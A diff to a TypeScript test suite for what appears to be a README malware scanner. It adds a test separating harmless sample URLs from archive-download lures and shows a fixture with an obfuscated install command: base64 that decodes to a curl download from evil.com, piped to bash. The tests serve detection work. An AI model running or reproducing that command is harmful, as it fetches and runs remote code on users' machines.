@@ -293,6 +293,26 @@ describe("hardening rules & evasion fixes", () => {
     expect(rulesOf(d)).not.toContain("README_ARCHIVE_LURE");
   });
 
+  it("does not take an external URL repeated in sample code for a download funnel", () => {
+    const zip = "https://example.org/dataset.zip";
+    const links = Array.from({ length: 10 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(" ");
+    const sample = (assign: string, url = zip) => `\`\`\`\n${`${assign}"${url}"\nfetch(link)\n`.repeat(3)}\`\`\`\n${links}`;
+    const verdict = (readme: string) => rulesOf(data({ readme })).includes("README_ARCHIVE_LURE");
+
+    expect(verdict(sample("eg_link = "))).toBe(false);
+    expect(verdict(sample("const link = "))).toBe(false);
+    expect(rulesOf(data({ readme: sample("eg_link = ") }))).toContain("ARCHIVE_DOWNLOAD_LINK");
+
+    // Links people click, PowerShell that runs, and lures that point sample code at their own archive.
+    expect(verdict(`${`[Download](${zip}) `.repeat(3)}${links}`)).toBe(true);
+    expect(verdict(`${`<a href = "${zip}">Download</a> `.repeat(3)}${links}`)).toBe(true);
+    expect(verdict(sample("$url = "))).toBe(true);
+    expect(verdict(sample(`$${"a".repeat(90)} = `))).toBe(true);
+    expect(verdict(sample("base_url = ", "https://raw.githubusercontent.com/someone/tool/main/tool_1.4.zip"))).toBe(true);
+    // Nothing but the archive: still a funnel, sample code or not.
+    expect(verdict(`link = "${zip}"\nlink = "${zip}"`)).toBe(true);
+  });
+
   it("flags obfuscated base64-pipe-shell and encoded PowerShell install commands as critical", () => {
     const b64 = "Run:\n```sh\necho Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | base64 -d | bash\n```";
     expect(rulesOf(data({ readme: b64 }))).toContain("OBFUSCATED_INSTALL_COMMAND");
